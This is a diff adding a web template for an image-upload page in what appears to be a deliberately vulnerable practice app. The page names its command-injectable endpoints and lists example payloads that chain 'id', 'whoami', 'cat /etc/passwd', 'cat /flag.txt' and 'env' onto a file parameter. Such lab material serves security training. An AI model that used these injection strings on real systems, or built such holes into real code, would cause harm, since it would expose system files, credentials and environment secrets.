@@ -1,0 +1,49 @@
+<%- include('layout', { body: `
+  <h1 style="margin-bottom: 20px;">Upload Image</h1>
+
+  <div class="card" style="max-width: 600px;">
+    <form method="POST" action="/image/upload" enctype="multipart/form-data">
+      <label>Title</label>
+      <input type="text" name="title" required placeholder="Image title">
+
+      <label>Description</label>
+      <textarea name="description" rows="3" placeholder="Describe your image..."></textarea>
+
+      <label>Image File</label>
+      <input type="file" name="image" accept="image/*" required
+             style="padding: 10px; background: rgba(0,0,0,0.3);">
+
+      <button type="submit" class="btn" style="width: 100%; margin-top: 20px;">Upload</button>
+    </form>
+  </div>
+
+  <div class="hint" style="margin-top: 30px;">
+    <strong>Hint:</strong> Check out the image processing endpoints:
+    <ul style="margin-top: 5px; margin-left: 20px;">
+      <li><code>POST /image/process</code> - Process uploaded images</li>
+      <li><code>GET /image/metadata?file=</code> - Get image metadata (command injection!)</li>
+      <li><code>POST /image/convert</code> - Convert images (command injection!)</li>
+      <li><code>GET /image/resize?file=&w=&h=</code> - Resize images</li>
+    </ul>
+  </div>
+
+  <div class="card" style="margin-top: 20px;">
+    <h3 style="color: #ff6b6b; margin-bottom: 15px;">Command Injection Examples</h3>
+    <pre style="font-size: 0.85em;">
+# Via metadata endpoint:
+/image/metadata?file=test.jpg;id
+/image/metadata?file=test.jpg\`whoami\`
+/image/metadata?file=test.jpg|cat /etc/passwd
+
+# Via convert endpoint (POST):
+{
+  "input": "test.jpg",
+  "output": "out.jpg",
+  "options": "; cat /flag.txt"
+}
+
+# Read environment variables:
+/image/metadata?file=;env
+    </pre>
+  </div>
+` }) %>
